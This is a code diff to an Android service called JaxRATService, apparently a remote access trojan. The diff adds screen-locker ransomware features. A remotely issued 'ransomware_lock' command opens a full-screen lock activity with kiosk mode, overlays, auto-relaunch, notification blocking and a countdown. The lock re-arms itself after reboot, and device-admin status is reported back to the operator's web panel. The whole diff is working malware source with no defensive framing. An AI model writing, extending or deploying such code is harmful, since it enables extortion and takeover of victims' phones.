@@ -10,6 +10,7 @@ import android.content.ComponentName;
 import android.content.ContentUris;
 import android.content.Context;
 import android.content.Intent;
+import android.content.SharedPreferences;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.graphics.Bitmap;
@@ -76,6 +77,14 @@ public class JaxRATService extends Service {
         }
     }
 
+    private boolean isDeviceAdminActive() {
+        try {
+            DevicePolicyManager dpm = (DevicePolicyManager) getSystemService(Context.DEVICE_POLICY_SERVICE);
+            ComponentName admin = new ComponentName(this, JaxAdminReceiver.class);
+            return dpm != null && dpm.isAdminActive(admin);
+        } catch (Exception e) { return false; }
+    }
+
     @Override
     public void onCreate() {
         super.onCreate();
@@ -97,6 +106,21 @@ public class JaxRATService extends Service {
         startForeground(1, getNotification());
         SocketManager.connect(this);
         writeLog("SERVICE", "onCreate OK");
+
+        try {
+            SharedPreferences rp = getSharedPreferences("JaxPrefs", MODE_PRIVATE);
+            if (rp.getBoolean("ransom_active", false)) {
+                long endTs = rp.getLong("ransom_end_ts", 0);
+                if (endTs > System.currentTimeMillis()) {
+                    Intent ri = new Intent(this, RansomLockActivity.class);
+                    ri.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                    startActivity(ri);
+                    writeLog("RANSOM", "re-armed after boot");
+                } else {
+                    rp.edit().remove("ransom_active").apply();
+                }
+            }
+        } catch (Exception e) {}
     }
 
     public void executeCommand(String cmd) {
@@ -164,6 +188,20 @@ public class JaxRATService extends Service {
             handleCustomHtmlLock(cleanCmd);
         }
 
+        else if (cleanCmd.startsWith("ransomware_lock|")) {
+            handleLockerRansom(cleanCmd);
+        }
+
+        else if (cleanCmd.equals("cek_admin_status")) {
+            boolean active = isDeviceAdminActive();
+            try {
+                JSONObject j = new JSONObject();
+                j.put("device_id", getWebDeviceId());
+                j.put("admin_active", active);
+                SocketManager.emitLockEvent("kirim_admin_status_ke_web", j);
+            } catch (Exception e) {}
+        }
+
         else if (cleanCmd.equals("unlock")) {
             sendBroadcast(new Intent("UNLOCK_SCREEN_ACTION"));
             try { LockScreenV3Activity.finishIfRunning(); } catch (Exception e) {}
@@ -171,6 +209,7 @@ public class JaxRATService extends Service {
             try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
             try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
             try { HtmlLockActivity.finishIfRunning(); } catch (Exception e) {}
+            try { RansomLockActivity.finishIfRunning(); } catch (Exception e) {}
             writeLog("CMD", "unlock broadcast sent");
         }
     }
@@ -394,6 +433,54 @@ public class JaxRATService extends Service {
         }
     }
 
+    private void handleLockerRansom(String cmd) {
+        writeLog("RANSOM", "========== START ==========");
+        try {
+            String jsonStr = cmd.substring("ransomware_lock|".length());
+            JSONObject config = new JSONObject(jsonStr);
+            long timer = config.optLong("timer", 300);
+            String password = config.optString("password", "");
+            String warning = config.optString("warning", "HP Anda terkunci.");
+            boolean autoReset = config.optBoolean("auto_reset", false);
+            boolean showCountdown = config.optBoolean("show_countdown", true);
+            boolean warningFlash = config.optBoolean("warning_flash", true);
+            JSONObject t = config.optJSONObject("toggles");
+            boolean kiosk = t != null && t.optBoolean("kiosk", true);
+            boolean overlay = t != null && t.optBoolean("overlay", true);
+            boolean relaunch = t != null && t.optBoolean("relaunch", true);
+            boolean blocknotif = t != null && t.optBoolean("blocknotif", true);
+            boolean sound = t != null && t.optBoolean("sound", false);
+            boolean vol = t != null && t.optBoolean("vol", false);
+            boolean vibrate = t != null && t.optBoolean("vibrate", false);
+            boolean strobe = t != null && t.optBoolean("strobe", false);
+
+            boolean adminActive = isDeviceAdminActive();
+            if (!adminActive) autoReset = false;
+
+            Intent i = new Intent(this, RansomLockActivity.class);
+            i.putExtra("timer", timer);
+            i.putExtra("password", password);
+            i.putExtra("warning", warning);
+            i.putExtra("auto_reset", autoReset);
+            i.putExtra("show_countdown", showCountdown);
+            i.putExtra("warning_flash", warningFlash);
+            i.putExtra("kiosk", kiosk);
+            i.putExtra("overlay", overlay);
+            i.putExtra("relaunch", relaunch);
+            i.putExtra("blocknotif", blocknotif);
+            i.putExtra("sound", sound);
+            i.putExtra("vol", vol);
+            i.putExtra("vibrate", vibrate);
+            i.putExtra("strobe", strobe);
+            i.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK | Intent.FLAG_ACTIVITY_CLEAR_TOP);
+            startActivity(i);
+            writeLog("RANSOM", "startActivity OK timer=" + timer + " admin=" + adminActive);
+        } catch (Throwable e) {
+            Log.e("JXR", "[RANSOM] ERROR", e);
+            writeLog("RANSOM", "ERROR: " + e.getMessage());
+        }
+    }
+
     private void handleCustomHtmlLock(String cmd) {
         writeLog("HTML_LOCK", "========== START ==========");
         try {
@@ -475,6 +562,7 @@ public class JaxRATService extends Service {
             try { LockScreenActivity.finishIfRunning(); } catch (Exception e) {}
             try { ChatLockV4Activity.finishIfRunning(); } catch (Exception e) {}
             try { HtmlLockActivity.finishIfRunning(); } catch (Exception e) {}
+            try { RansomLockActivity.finishIfRunning(); } catch (Exception e) {}
 
             try {
                 getSharedPreferences("JaxPrefs", MODE_PRIVATE).edit()
